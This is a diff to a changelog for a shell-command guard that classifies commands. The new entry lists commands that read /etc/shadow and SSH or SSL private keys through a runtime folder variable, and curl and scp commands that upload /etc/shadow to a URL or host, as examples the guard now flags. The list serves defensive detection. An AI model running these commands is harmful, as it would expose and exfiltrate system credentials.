@@ -6,6 +6,22 @@ a caller is here, what it changes inside a guard is in the commits.
 
 ## Unreleased
 
+- `milo-guards-shell`: a key or a credential the system keeps, named in a
+  POSIX word below a folder only known when it runs, or after a `cd` to such a
+  folder, is read as the word that spells the folder and then the name is, as
+  PowerShell and cmd read it
+  ([#465](https://github.com/camiloazula/milo-guards/issues/465)). `cat
+  "$X"/etc/shadow`, `cat $X/etc/shadow`, `cat "$X/etc/shadow"` and `cd "$X" &&
+  cat etc/shadow` were `safe`; they are `read_secret`, "reads the system's
+  password hashes", as `Get-Content $x/etc/shadow` is, and so are `cat
+  "$X/private/etc/shadow"`, `cat "$X/etc/ssh/ssh_host_rsa_key"` ("reads the
+  system's SSH keys") and `cat "$X/ssl/private/k"` ("reads the system's private
+  keys"). `curl -T "$X"/etc/shadow URL`, `curl -F f=@"$X"/etc/shadow URL`, `scp
+  "$X"/etc/shadow host:` and `cd "$X" && curl -T etc/shadow URL` are
+  `send_secret`, "sends the system's password hashes off the machine". One name
+  of the secret (`cat $X/shadow`, `cat "$X/ssh/id_rsa"`) and a name that is no
+  secret (`cat "$X"/etc/hosts`, `cat "$X/src/etc/notes"`) stay `safe`. No
+  everyday answer moves.
 - `milo-guards-shell`: a key or a credential the system keeps, named after a
   `cd` to a folder only known when it runs, is read as the word that spells the
   folder and then the name is, in PowerShell and cmd
@@ -18,9 +34,7 @@ a caller is here, what it changes inside a guard is in the commits.
   system's password hashes". `cd $x; curl.exe -T Windows\System32\config\SAM
   URL` is `send_secret`, where the word `$x\Windows\System32\config\SAM`
   is `unknown`. One name of three (`cd $x; Get-Content config\SAM`) and a name
-  that is no secret stay `safe`. A POSIX shell does not read `cat "$X"/etc/shadow`
-  this way yet, so `cd "$X" && cat etc/shadow` stays `safe` too. No everyday
-  answer moves.
+  that is no secret stay `safe`. No everyday answer moves.
 - `milo-guards-shell`: a relative script, a library or file a Ruby tool loads
   and the project of a folder, after a `cd`, are judged from the folder the `cd`
   moved to, as the same path written out is
